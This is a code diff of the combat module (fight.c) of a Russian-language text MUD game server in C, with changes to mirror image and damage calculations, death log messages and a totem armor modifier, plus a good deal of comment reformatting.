@@ -39,6 +39,8 @@
 #include "recycle.h"
 
 
+//static char const rcsid[] =
+   // "$Id: fight.c,v 1.176.2.177 2014/01/25 21:42:32 mud Exp $";
 
 int vampire_update(CHAR_DATA *ch);
 int hmm_update(CHAR_DATA *ch);
@@ -66,10 +68,8 @@ void disarm(CHAR_DATA *ch, CHAR_DATA *victim , bool secondary);
 bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary);
 bool check_filter(CHAR_DATA *ch, CHAR_DATA *victim);
 float check_material(OBJ_DATA *obj, int16_t dt);
-float get_style_multiplier(CHAR_DATA *ch);
 bool can_mob_move(CHAR_DATA *ch, int door);
 bool check_recovery(CHAR_DATA *victim, CHAR_DATA *ch);
-
 
 void mob_ai(CHAR_DATA *ch) {}
 
@@ -116,49 +116,33 @@ void daze_state(CHAR_DATA *ch, int npulse)
 	ch->daze = UMAX(ch->daze, npulse);
 }
 
-bool check_mirror_image(CHAR_DATA *ch, CHAR_DATA *victim) {
-	int chance;
-	AFFECT_DATA *paf;
+bool check_mirror_image(CHAR_DATA *ch, CHAR_DATA *victim)
+{
+    int chance;
+    AFFECT_DATA *paf;
 
-	if (!IS_AWAKE(victim))
-		return FALSE;
+    if (!IS_AWAKE(victim))
+        return FALSE;
 
-	if (!is_affected(victim, gsn_mirror_image))
-		return FALSE;
+    if (!is_affected(victim, gsn_mirror_image))
+        return FALSE;
 
-	/*Устанавливаем начальный шанс.*/
-	chance = 5;
+    //Устанавливаем начальный шанс.
+    chance = 5;
 
-	/*Учитываем прокачку заклинания (умения)
-    */
-	chance += get_skill(victim, gsn_mirror_image) / 5;
+    //Учитываем прокачку заклинания (умения)
+    chance += get_skill(victim, gsn_mirror_image) / 5;
 
-	/*Находим аффект зеркальных отражений*/
-	paf = affect_find(victim->affected, gsn_mirror_image);
+    //Находим аффект зеркальных отражений
+    paf = affect_find(victim->affected, gsn_mirror_image);
 
-	/*Вычитаем разницу в уровнях чара и каста
-    */
-	chance += (paf->level-ch->level);
+    //Вычитаем разницу в уровнях чара и каста
+    chance -= (ch->level - paf->level) / 5;
 
+    chance += 2*(get_curr_stat(victim, STAT_WIS) - get_curr_stat(ch, STAT_WIS));
+    chance += 2*(get_curr_stat(victim, STAT_INT) - get_curr_stat(ch, STAT_INT));
 
-	/* ЗЕРКАЛКИ ЗАВИСИЯТ ОТ РАЗНИЦЫ СТАТОВ ДЕРУЩИХСЯ. ДЛЯ МОБОВ СТАТЫ 23 по умолчанию взято с средних статов человека. 3% за 1 стат */
-	if (!IS_NPC(ch)) {
-		chance += 3 * (get_curr_stat(victim, STAT_WIS) + get_curr_stat(victim, STAT_INT) - get_curr_stat(ch, STAT_WIS) - get_curr_stat(ch, STAT_INT));
-	} else {
-		chance += 3 * (get_curr_stat(victim, STAT_WIS) + get_curr_stat(victim, STAT_INT) - 2 * AVG_STAT - 1);
-	}
-    
-    /* СМЫСЛ ОДЕВАТСЬЯ В СТАТЫ, ЕСЛИ НЕ ДООДЕЛИ СТАТЫ - ИМЕЕМ ШТРАФЫ = 2% за 1 стат */
-	/* ПРИ НЕ ДООДЕТОЙ СТАТЕ ШТРАФ ДВОИТСЯ И ЭТО ПРАВИЛЬНО НЕ ДОПОУЛЧАЕм 3% выше и 2% тут*/
-    chance -= 2*(get_max_stat(victim, STAT_WIS) - get_curr_stat(victim, STAT_WIS));
-    chance -= 2*(get_max_stat(victim, STAT_INT) - get_curr_stat(victim, STAT_INT));
-
-	/* Учитываем стили боя: если мы в оборонке +20% и -20% если в атаке
-	 * Если вараг в оборонке +20% и -20% если враг в атаке. Враг NPC без стиля или стль 1 по дефлоту*/
-	chance *= get_style_multiplier(victim) + get_style_multiplier(ch) - 1;
-
-
-	if (number_percent() >= chance)
+    if (number_percent() >= chance)
         return FALSE;
 
     act("{WАтака $n1 попадает по твоему зеркальному отражению!{x",ch, NULL, victim, TO_VICT);
@@ -169,7 +153,7 @@ bool check_mirror_image(CHAR_DATA *ch, CHAR_DATA *victim) {
 bool check_gritstorm(CHAR_DATA *ch, CHAR_DATA *victim)
 {
     int chance;
-    AFFECT_DATA *paf;    
+    AFFECT_DATA *paf;
 
     if (!IS_AWAKE(victim))
         return FALSE;
@@ -177,20 +161,16 @@ bool check_gritstorm(CHAR_DATA *ch, CHAR_DATA *victim)
     if (!is_affected(victim, gsn_gritstorm))
         return FALSE;
 
-    /*Устанавливаем начальный шанс.
-    */
+    //Устанавливаем начальный шанс.
     chance = 20;
 
-    /*Учитываем прокачку заклинания (умения)
-    */
+    //Учитываем прокачку заклинания (умения)
     chance += get_skill(victim, gsn_gritstorm) / 5;
 
-    /*Находим аффект вихрь осколков
-    */
-    paf = affect_find(victim->affected, gsn_gritstorm); 
+    //Находим аффект вихрь осколков
+    paf = affect_find(victim->affected, gsn_gritstorm);
 
-    /*Вычитаем разницу в уровнях чара и каста
-    */
+    //Вычитаем разницу в уровнях чара и каста
     chance -= (ch->level - paf->level) / 5;
 
     if (number_percent() >= chance)
@@ -284,7 +264,7 @@ void shield_damage(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int64_t aff)
     }
 
     victim->hit = UMIN(victim->max_hit, victim->hit + real_dam);
-    damage(victim, ch, real_dam, sn, dam_type, (aff != AFF_DEATH_AURA), NULL);
+    damage(victim, ch, real_dam*5, sn, dam_type, (aff != AFF_DEATH_AURA), NULL);
 
     /*        if (!IS_NPC(ch) && ch->level >= LEVEL_IMMORTAL && ch->hit < 1)
      ch->hit = 1; */
@@ -331,7 +311,7 @@ float get_style_multiplier(CHAR_DATA *ch)
     case CARE_STYLE:
 	return 1 + (float)(get_skill(ch, gsn_care_style)) / 500;
     default:
-	bugf("Bad style!!!"); /*Предположительно для мобов*/
+	bugf("Bad style!!!");
 	return 1;
     }
 }
@@ -402,9 +382,15 @@ void for_killed_skills(CHAR_DATA *ch, CHAR_DATA *victim)
     if (IS_IMMORTAL(victim) && !IS_SWITCHED(victim))
 	return;
 
-    sprintf(buf, "%s умирает от рук %s в %s [room %d]",
+    if (ch != victim)
+	sprintf(buf, "%s умирает от рук %s в %s [room %d]",
 	    (IS_NPC(victim) ? victim->short_descr : victim->name),
 	    (IS_NPC(ch) ? cases(ch->short_descr, 1) : cases(ch->name, 1)),
+	    victim->in_room != NULL ? victim->in_room->name : "неизвестно",
+	    victim->in_room != NULL ? victim->in_room->vnum : 0);
+    else
+	sprintf(buf, "%s умирает своим ходом в %s [room %d]",
+	    (IS_NPC(victim) ? victim->short_descr : victim->name),
 	    victim->in_room != NULL ? victim->in_room->name : "неизвестно",
 	    victim->in_room != NULL ? victim->in_room->vnum : 0);
 
@@ -596,7 +582,7 @@ void char_in_room_update(CHAR_DATA *ch)
 
     if (!ch->in_room)
         return;
-    
+
     for (obj = ch->in_room->contents; obj; obj = obj->next_content)
     {
 
@@ -608,7 +594,7 @@ void char_in_room_update(CHAR_DATA *ch)
 	chance  = obj->level;
 
 	if (obj->pIndexData->vnum == OBJ_VNUM_LIGHTNING)
-	{                   
+	{
 	    if (weather_info.sky < SKY_RAINING)
 	    {
         	extract_obj(obj, FALSE, FALSE);
@@ -657,7 +643,7 @@ void char_in_room_update(CHAR_DATA *ch)
 
 	    case CLOUD_POISON:
 		if (!saves_spell(obj->level, ch, DAM_POISON))
-		{		    
+		{
 		    chance -= 5*(obj->value[1] - obj->timer);
 		    if (number_range(1,1000) <= chance)
 			poison_effect(ch, obj->level/4, dam/8, TARGET_CHAR, ch);
@@ -681,7 +667,7 @@ void char_in_room_update(CHAR_DATA *ch)
 		    if (!saves_spell(obj->level, ch, DAM_FIRE)
 		    && !is_affected(ch,gsn_protection_sphere)
 		    && damage(ch, ch, dam, gsn_flame_cloud, DAM_FIRE, FALSE, NULL))
-		    {		
+		    {
 			send_to_char("Пламя огненного облака поражает тебя.\n\r", ch);
 			chance += 10*(obj->value[1] - obj->timer);
 			if (!is_affected(ch,gsn_immolation) && number_range(1,1000) <= chance)
@@ -716,6 +702,7 @@ bool check_parse_name(char *argument, bool newbie);
  * Control the fights going on.
  * Called periodically by update_handler.
  */
+
 void violence_update(void)
 {
     CHAR_DATA *ch;
@@ -726,6 +713,7 @@ void violence_update(void)
 
     LIST_FOREACH_SAFE(ch, &char_list, link, ch_next)
     {
+	debugch1 = ch;
 	if (!IS_VALID(ch))
 	{
 	    if (!IS_NPC(ch))
@@ -748,10 +736,9 @@ void violence_update(void)
 	    /* Fucking hack.... */
 /*	    AFFECT_DATA *paf, *paf_next;
 	    int i = 0;
-	    
 
 	    if (ch->desc && ch->desc->connected == CON_PLAYING && !check_parse_name(ch->name, FALSE))
-		bugf("Incorrect name '%s' Id: %ld  Cases: %s %s %s %s %s", ch->name, ch->id, 
+		bugf("Incorrect name '%s' Id: %ld  Cases: %s %s %s %s %s", ch->name, ch->id,
 		     ch->pcdata->cases[0], ch->pcdata->cases[1], ch->pcdata->cases[2], ch->pcdata->cases[3], ch->pcdata->cases[4]);
 
 	    for (paf = ch->affected; paf != NULL; paf = paf->next)
@@ -806,21 +793,19 @@ void violence_update(void)
 	if (ch->in_room == NULL)
 	    continue;
 
-	if (ch->in_room->sector_type == SECT_AIR 
-	&& !IS_AFFECTED(ch, AFF_FLYING) 
+	if (ch->in_room->sector_type == SECT_AIR
+	&& !IS_AFFECTED(ch, AFF_FLYING)
 	&& (!MOUNTED(ch) || !IS_AFFECTED(MOUNTED(ch), AFF_FLYING)))
-	{
 	    check_air(ch);
-	}
 
         if (!IS_VALID(ch))
 	{
 	    if (!IS_NPC(ch))
 		VALIDATE(ch);
-	    
+
 	    continue;
 	}
-	
+
         if (MOUNTED(ch))
         {
 	    CHAR_DATA *gch;
@@ -838,7 +823,7 @@ void violence_update(void)
 	if (IS_NPC(ch))
 	{
 	    int door;
-	    
+
 	    if (ch->spec_fun)
 	    {
 		int i;
@@ -1074,7 +1059,7 @@ void check_assist(CHAR_DATA *ch, CHAR_DATA *victim)
 	    }
 
 	    /* clan mob check */
-	    if (IS_NPC(rch) && IS_SET(rch->off_flags, ASSIST_CLAN) 
+	    if (IS_NPC(rch) && IS_SET(rch->off_flags, ASSIST_CLAN)
 		&& is_clan(ch) && ch->clan == rch->clan)
 	    {
 		multi_hit (rch, victim, TYPE_UNDEFINED);
@@ -1097,10 +1082,10 @@ void check_assist(CHAR_DATA *ch, CHAR_DATA *victim)
 
 	    /* now check the NPC cases */
 
-	    if (IS_NPC(ch) 
-		&& !IS_AFFECTED(ch, AFF_CHARM) 
+	    if (IS_NPC(ch)
+		&& !IS_AFFECTED(ch, AFF_CHARM)
 		&& !IS_AFFECTED(rch, AFF_CHARM)
-		&& rch->mount == NULL)	/*У всех == NULL, кроме лошадок с хозяином.*/
+		&& rch->mount == NULL)	//У всех == NULL, кроме лошадок с хозяином.
 	    {
 		if ((IS_NPC(rch) && IS_SET(rch->off_flags, ASSIST_ALL))
 		    || (IS_NPC(rch) && rch->group && rch->group == ch->group)
@@ -1145,7 +1130,6 @@ void check_assist(CHAR_DATA *ch, CHAR_DATA *victim)
     }
 }
 
-/* ОТБИТЬ АТАКУ */
 void strip_fight_off(CHAR_DATA *ch, CHAR_DATA *victim)
 {
     CHAR_DATA *orig;
@@ -1161,13 +1145,12 @@ void strip_fight_off(CHAR_DATA *ch, CHAR_DATA *victim)
     orig = IS_SWITCHED(ch) ? ch = CH(ch->desc) : ch;
 
     if (!IS_NPC(orig) && orig->pcdata)
-	orig->pcdata->avg_dam = orig->pcdata->avg_dam > 0 ? 
-	    (orig->pcdata->avg_dam + orig->pcdata->dam_tick) / 2 : 
+	orig->pcdata->avg_dam = orig->pcdata->avg_dam > 0 ?
+	    (orig->pcdata->avg_dam + orig->pcdata->dam_tick) / 2 :
 	    orig->pcdata->dam_tick;
 
     orig->pcdata->dam_tick = 0;
 }
-
 /*
  * Do one group of attacks.
  */
@@ -1292,7 +1275,7 @@ void multi_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt)
     if (number_percent() < chance + bk)
     {
 	if (MOUNTED(victim) && UMAX(2, fom/4-mdam*3) > number_percent())
-	{	    
+	{
 	    one_hit(ch, victim->mount, dt , FALSE);
 	    mdam++;
 	}
@@ -1447,7 +1430,7 @@ void multi_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt)
 void mob_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt)
 {
     int chance, number, fom = 0, mdam = 0;
-    CHAR_DATA *vch, *vch_next;    
+    CHAR_DATA *vch, *vch_next;
 
     if (!IS_VALID(ch) || !IS_VALID(victim))
 	return;
@@ -1511,7 +1494,7 @@ void mob_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt)
 	}
 	else
 	    one_hit(ch, victim, dt, FALSE);
-	
+
     }
 
     if (ch->fighting != victim)
@@ -1525,7 +1508,7 @@ void mob_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt)
     if (number_percent() < chance)
     {
 	if (MOUNTED(victim) && UMAX(2, fom/4-mdam*3) > number_percent())
-	{	    
+	{
 	    one_hit(ch, victim->mount, dt, FALSE);
 	    mdam++;
 	}
@@ -1727,7 +1710,7 @@ int check_magic_armor(CHAR_DATA *ch)
 
     for (paf = ch->affected; paf != NULL; paf = paf->next)
     {
-	if (paf->where == TO_AFFECTS 
+	if (paf->where == TO_AFFECTS
 	&& paf->location == APPLY_AC)
 	    res += paf->modifier;
     }
@@ -1736,9 +1719,9 @@ int check_magic_armor(CHAR_DATA *ch)
 
 int check_weapon_armor(CHAR_DATA *ch)
 {
-    return (100 +(GET_AC(ch, AC_PIERCE) + GET_AC(ch, AC_BASH) 
-		+ GET_AC(ch, AC_EXOTIC) + GET_AC(ch, AC_SLASH)) / 4) 
-	- check_magic_armor(ch) 
+    return (100 +(GET_AC(ch, AC_PIERCE) + GET_AC(ch, AC_BASH)
+		+ GET_AC(ch, AC_EXOTIC) + GET_AC(ch, AC_SLASH)) / 4)
+	- check_magic_armor(ch)
 	- (IS_AWAKE(ch) ? dex_app[get_curr_stat(ch,STAT_DEX)].defensive : 0);
 }
 
@@ -1782,8 +1765,8 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
     if (dt == TYPE_UNDEFINED)
     {
 	dt = TYPE_HIT;
-	if (wield != NULL && wield->item_type == ITEM_WEAPON)	
-	    if (is_lycanthrope(ch) 
+	if (wield != NULL && wield->item_type == ITEM_WEAPON)
+	    if (is_lycanthrope(ch)
 		&& ((paf = affect_find(ch->affected, gsn_claws)) != NULL)
 		&& ch->mana > 5)
 		dt += attack_lookup_dam(paf->bitvector);
@@ -1795,7 +1778,7 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
 
     if (dt < TYPE_HIT)
 	if (wield != NULL)
-	    if (is_lycanthrope(ch) 
+	    if (is_lycanthrope(ch)
 		&& ((paf = affect_find(ch->affected, gsn_claws)) != NULL)
 		&& ch->mana > 5)
 		dam_type = paf->bitvector;
@@ -1818,7 +1801,7 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
     if (IS_NPC(ch))
     {
 	thac0_00 = 20;
-	thac0_32 = -4;   
+	thac0_32 = -4;
 
 	if (IS_SET(ch->act, ACT_WARRIOR))
 	    thac0_32 = -10;
@@ -1932,12 +1915,12 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
 
 /*-New calculate to-hit-armor-class-0 versus armor.--------------------------*/
 
-/*Для обеспечения более детального учета значений thac0 и ac, изменим 
-*стандартный DND (20), увеличив до 200 (20*10).
-*
-*Определение начального значения thac0
-*/
-    if (IS_NPC(ch)) {
+//Для обеспечения более детального учета значений thac0 и ac, изменим
+//стандартный DND (20), увеличив до 200 (20*10).
+
+//Определение начального значения thac0
+    if (IS_NPC(ch))
+    {
 	thac0_00 = 150;
 	thac0_32 = 0;
 
@@ -1949,45 +1932,40 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
 	    thac0_32 = 10;
 	else if (IS_SET(ch->act, ACT_MAGE))
 	    thac0_32 = 20;
-    } else {
-		thac0_00 = class_table[ch->classid].thac0_00 * 10;
-		thac0_32 = class_table[ch->classid].thac0_32 * 10;
+    }
+    else
+    {
+	thac0_00 = class_table[ch->class].thac0_00 * 10;
+	thac0_32 = class_table[ch->class].thac0_32 * 10;
     }
 
-/*Интерполяция по уровню
-*/
+//Интерполяция по уровню
     thac0  = interpolate(ch->level, thac0_00, thac0_32);
 
-/*Сглаживание 1
-*/
+//Сглаживание 1
     if (thac0 < 0)
 	thac0 = thac0/2;
 
-/*Сглаживание 2
-*/
+//Сглаживание 2
     if (thac0 < -25)
 	thac0 = -25 + (thac0 + 25) / 2;
 
-/*Учет силы - пробиваемость брони
-*/
+//Учет силы - пробиваемость брони
     if (IS_NPC(ch))
 	thac0 -= str_app[get_curr_stat(ch, STAT_STR)].tohit * 2;
     else
 	thac0 -= str_app[get_curr_stat(ch, STAT_STR)].tohit * 3;
 
-/*Хитролл и лидерство в зависимости от состояния (верхом и стоя)
-*/
+//Хитролл и лидерство в зависимости от состояния (верхом и стоя)
     thac0 -= (MOUNTED(ch) ? 25 + get_skill(ch, gsn_fight_on_mount)/6 : 50)
 	* (GET_HITROLL(ch)*2 + get_leadership(ch, TRUE)) / 100;
 
-/*Учет умения владеть оружием
-*/
+//Учет умения владеть оружием
     thac0 += 25 * (120 - skill) / 100;
 
     siz = ch->size - victim->size;
 
-/*Учет специальных умений персонажа
-*/
+//Учет специальных умений персонажа
     if (dt == gsn_backstab || dt == gsn_dual_backstab)
     {
 	thac0 -= get_skill(ch, gsn_backstab) / 2;
@@ -2009,8 +1987,7 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
 	if (siz > 0)
 	    thac0 = thac0 * (100 - siz*5) / 100;
 
-/*Сглаживание 3
-*/
+//Сглаживание 3
 	if (thac0 < -100)
 	    thac0 = -100 + (thac0 + 100) / 2;
     }
@@ -2021,8 +1998,7 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
     if (dt == gsn_ambush_move)
 		thac0 -= get_skill(ch, gsn_ambush_move) / 2;
 
-/*Определение значения ac
-*/
+//Определение значения ac
     switch(dam_type)
     {
     case(DAM_PIERCE):
@@ -2039,13 +2015,11 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
 	break;
     };
 
-/*Сглаживание 1
-*/
+//Сглаживание 1
     if (victim_ac < -50)
 	victim_ac = (victim_ac + 50) / 2 - 50;
 
-/*Сглаживание 2
-*/
+//Сглаживание 2
     if (victim_ac < -150)
 	victim_ac = (victim_ac + 150) / 2 - 150;
 
@@ -2080,7 +2054,18 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
     if (MOUNTED(ch) && number_percent() < get_skill(ch, gsn_fight_on_mount))
 	stop_fighting(MOUNTED(ch), FALSE);
 
-    thac = URANGE(0 ,thac0 - victim_ac, 100); /* 50% максимум прикрыться броней*/
+    thac = URANGE(0 ,thac0 - victim_ac, 100); // 50% максимум прикрыться броней
+
+/* тотем минусует арморкласс противника */
+	{
+		OBJ_DATA *objt;
+		AFFECT_DATA *aft;
+
+		if ((objt = get_eq_char(ch, WEAR_TOTEM)) && objt->item_type == ITEM_ALIVE && objt->value[0] > 0) // зверушка есть и сыта
+			for (aft = objt->pIndexData->affected; aft != NULL; aft = aft->next)
+				if (aft->location == APPLY_AC)
+					thac = UMAX(0, thac - aft->modifier*10);
+	}
 
     if (!IS_NPC(ch) && IS_SET(ch->act, PLR_SHOW_DAMAGE))
 	printf_to_char("{B(%d %d %d>%d) {x", ch, thac0, victim_ac, diceroll, thac);
@@ -2095,10 +2080,9 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
 	if (MOUNTED(ch))
 	    check_improve (ch, victim, gsn_fight_on_mount, FALSE, 30);
 
-/*Попортим броню, если попали
-*/
+//Попортим броню, если попали
 	if (diceroll > 10
-	&& number_bits(2) == 0 
+	&& number_bits(2) == 0
 	&& !is_lycanthrope(victim))
 	    make_worse_condition(victim, 0 , number_bits(3) + 1, dam_type);
 
@@ -2142,15 +2126,13 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
 	    if (get_eq_char(ch, WEAR_SHIELD) == NULL)  /* no shield = more */
 		dam = dam * 11/10;
 
-	    
-	    /* ОРУЖЕНИЕ ЗАТОЧЕНО x2-x4 урона */
+	    /* sharpness! */
 	    if (IS_WEAPON_STAT(wield, WEAPON_SHARP))
 	    {
 		int percent;
 
 		if ((percent = number_percent()) <= (skill / 8))
 		    dam = 2 * dam + (dam * 2 * percent / 100);
-	/* 2x-4x */ 
 	    }
 	    /*
 	     * WEAPON_SLAY_*
@@ -2169,21 +2151,21 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
 	    if (IS_WEAPON_STAT(wield, WEAPON_SLAY_GOOD) && IS_GOOD(victim))
 		dam *= 1.3;
 
-	    if (IS_WEAPON_STAT(wield, WEAPON_SLAY_ANIMAL) 
+	    if (IS_WEAPON_STAT(wield, WEAPON_SLAY_ANIMAL)
 	      && ((IS_NPC(victim) && is_animal(victim))
-		|| (!IS_NPC(victim) && (victim->classid == CLASS_DRUID || victim->classid == CLASS_RANGER))))
+		|| (!IS_NPC(victim) && (victim->class == CLASS_DRUID || victim->class == CLASS_RANGER))))
 	    {
 		dam *= 1.3;
 	    }
 
-	    if (IS_WEAPON_STAT(wield, WEAPON_SLAY_UNDEAD) 
-	     && ((IS_NPC(victim) 
-	            && (IS_SET(victim->act, ACT_UNDEAD) 
+	    if (IS_WEAPON_STAT(wield, WEAPON_SLAY_UNDEAD)
+	     && ((IS_NPC(victim)
+	            && (IS_SET(victim->act, ACT_UNDEAD)
 	             || IS_SET(victim->form, FORM_UNDEAD)))
 	      || (!IS_NPC(victim)
-		    && (victim->classid == CLASS_NECROMANT
-		     || victim->classid == CLASS_NAZGUL
-		     || victim->classid == CLASS_VAMPIRE))))
+		    && (victim->class == CLASS_NECROMANT
+		     || victim->class == CLASS_NAZGUL
+		     || victim->class == CLASS_VAMPIRE))))
 	    {
 		dam *= 1.3;
 	    }
@@ -2226,19 +2208,19 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
 
 		if (ch->size == SIZE_SMALL)
 		{
-		    dam += dam * ((str_app[get_curr_stat(ch, STAT_DEX)].todam - 5 
+		    dam += dam * ((str_app[get_curr_stat(ch, STAT_DEX)].todam - 5
 			+ (siz < -2 ? siz : 0)) * 10)/(130 + 2*(LEVEL_HERO - ch->level));
 		}
 		else if (ch->size == SIZE_LARGE)
 		{
-		    dam += dam * ((str_app[get_curr_stat(ch, STAT_STR)].todam - 5 
+		    dam += dam * ((str_app[get_curr_stat(ch, STAT_STR)].todam - 5
 			+ (siz < 0 ? 7-siz : 0)) * 10)/(100 + 2*(LEVEL_HERO - ch->level));
 		}
 		else
 		{
-		    dam += dam * ((str_app[get_curr_stat(ch, STAT_DEX)].todam - 4) * 10) / 
+		    dam += dam * ((str_app[get_curr_stat(ch, STAT_DEX)].todam - 4) * 10) /
 			(120 + 2*(LEVEL_HERO - ch->level));
-		    dam += dam * ((str_app[get_curr_stat(ch, STAT_STR)].todam - 4) * 10) / 
+		    dam += dam * ((str_app[get_curr_stat(ch, STAT_STR)].todam - 4) * 10) /
 			(120 + 2*(LEVEL_HERO - ch->level));
 		}
 		if (siz > 0)
@@ -2248,7 +2230,7 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
 		{
 		    dam /= 2;
 		}
-		
+
 		dam =  dam * 4/5;
 	}
 
@@ -2270,8 +2252,7 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
 
     dam += (get_leadership(ch, FALSE)) * UMIN(100, skill)/100;
 
-/*Увеличиваем урон у оборотня в обличии зверя при потере хитов
-*/
+//Увеличиваем урон у оборотня в обличии зверя при потере хитов
     if (is_lycanthrope(ch) &&
     (100*ch->hit/ch->max_hit < 90))
 	dam += dam * UMIN(60, 90 - 100*ch->hit/ch->max_hit) / 80;
@@ -2336,12 +2317,12 @@ bool one_hit(CHAR_DATA *ch, CHAR_DATA *victim, int dt, bool secondary)
 
     dam *= (float) (multiplier_ch + multiplier_victim)/20;
 
-	/* ВЕСЬ УРОН ПО ГНОМАМ С РУКИ -33% */
-	if (victim->race == RACE_DWARF){
+	//bonus for dwarfs
+	if (victim->race == RACE_DWARF)
+	{
 		dam *= 2;
 		dam /= 3;
 	}
-
 
     result = damage(ch, victim, dam, dt, dam_type, TRUE, wield);
 
@@ -2496,7 +2477,7 @@ int damage(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
 	    bool show, OBJ_DATA *weapon)
 {
 
-    int out_dam = 0;
+	int out_dam = 0;
 
     if (ch && weapon == NULL && dt > 0 && dt < TYPE_HIT)
     {
@@ -2504,30 +2485,24 @@ int damage(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
 	    dam = dam * 110 / 100;
 	else
 	{
-	    dam = dam * mag_class[ch->classid] / 100;
-	    if (ch->race == RACE_VAMPIRE 
+	    dam = dam * mag_class[ch->class] / 100;
+	    if (ch->race == RACE_VAMPIRE
 	    && (!IS_OUTSIDE(ch) || time_info.hour>=20 || time_info.hour<=6))
 		dam = dam * 110 / 100;
 	}
-    }   
+    }
 
 	out_dam = adv_dam(ch, victim, dam, dt, dam_type, show, weapon, FALSE, 0);
-	
-/*    return adv_dam(ch, victim, dam, dt, dam_type, show, weapon, FALSE, 0);
-*/
+
+//    return adv_dam(ch, victim, dam, dt, dam_type, show, weapon, FALSE, 0);
 	return out_dam;
 }
 
-
-/*********************************************************
-* УМЕНИЕ ВОССТАНОВЛЕНИЕ (вскочить на ночи после падения) *
-**********************************************************/
 bool check_recovery(CHAR_DATA *victim, CHAR_DATA *ch)
 {
     bool ret = TRUE;
 
-/*    if (!IS_NPC(victim) && victim->position == POS_BASHED)
-*/
+//    if (!IS_NPC(victim) && victim->position == POS_BASHED)
     if (victim->position == POS_BASHED)
     {
 		if (number_percent() < get_skill(victim, gsn_recovery)/2)
@@ -2536,10 +2511,8 @@ bool check_recovery(CHAR_DATA *victim, CHAR_DATA *ch)
 	    	send_to_char("{5Ты оправляешься от падения и вскакиваешь на ноги.{x\n\r", victim);
 	    	act("{5$n оправляется от падения и вскакивает на ноги.{x", victim, NULL, NULL, TO_ROOM);
 	    	check_improve(victim, ch, gsn_recovery, TRUE, 12);
-	/*	    if (number_percent() < get_skill(victim, gsn_recovery))
-	*/
-	        victim->wait = 0; /*UMAX(0, victim->wait - skill_table[gsn_bash].beats);
-*/
+	//	    if (number_percent() < get_skill(victim, gsn_recovery))
+	        victim->wait = 0;//UMAX(0, victim->wait - skill_table[gsn_bash].beats);
 		}
 		else
 		{
@@ -2547,9 +2520,9 @@ bool check_recovery(CHAR_DATA *victim, CHAR_DATA *ch)
 	   		ret = FALSE;
 		}
     }
-/*    else 
-*       victim->position = POS_FIGHTING;
-*/
+//    else
+//        victim->position = POS_FIGHTING;
+
     return ret;
 }
 
@@ -2605,7 +2578,7 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
 	{
 	    /*фикс задравшей баги с двумя вызовами проверки is_safe	в храмах*/
 	    if (IS_NPC(ch) || (!IS_SET(ch->in_room->room_flags, ROOM_HOLY) && !IS_SET(ch->in_room->room_flags, ROOM_GUILD)))
-	    {		
+	    {
 		if (is_safe(ch, victim))
 		    return FALSE;
 
@@ -2632,7 +2605,7 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
 			return TRUE;
 		    }
 		}
-		
+
 		if (victim->timer <= 4)
 		    check_recovery(victim, ch);
 
@@ -2644,7 +2617,7 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
 	 * More charm stuff.
 	 */
 	    if (get_master(ch) == get_master(victim))
-	    {       
+	    {
 	        if (ch->master)
 		    stop_follower(ch);
 
@@ -2674,26 +2647,23 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
 	dam = 9 * dam / 10;
     }
 
-    /* САНКА половинит урон */
     if (dam > 1 && IS_AFFECTED(victim, AFF_SANCTUARY))
 	dam /= 2;
 
-    /* ПРИЗРАНАЯ АУРА половинит урон */
-    if (dam > 1 && is_affected(victim, gsn_ghostaura))
+    if (dam > 1 && is_affected(victim, gsn_ghost_aura))
 	dam /= 2;
 
-    /* Под молитвой по ЗЛЫМ и МЕРТВЫМ +50% */
     if (dam > 1 && is_affected(ch, gsn_prayer) && (IS_EVIL(victim) || IS_UNDEAD(victim)))
 	dam = dam * 3/2;
 
-    /* Под гримуаром по ДОБРЫМ +50% */
     if (dam > 1 && is_affected(ch, gsn_grimuar) && IS_GOOD(victim))
 	dam = dam * 3/2;
 
+    if (dam > 0 && is_affected(victim, gsn_mist) && check_mist(ch, victim))
+	dam = 0;
 
-
-    // ЗАЩИТА ОТ ЗЛА и ЗАЩИТА ОТ ДОБРА -25% урона
-    if (dam > 1 && ((IS_AFFECTED(victim, AFF_PROTECT_EVIL) && IS_EVIL(ch)) || (IS_AFFECTED(victim, AFF_PROTECT_GOOD) && IS_GOOD(ch))))
+    if (dam > 1 && ((IS_AFFECTED(victim, AFF_PROTECT_EVIL) && IS_EVIL(ch))
+		    || (IS_AFFECTED(victim, AFF_PROTECT_GOOD) && IS_GOOD(ch))))
     {
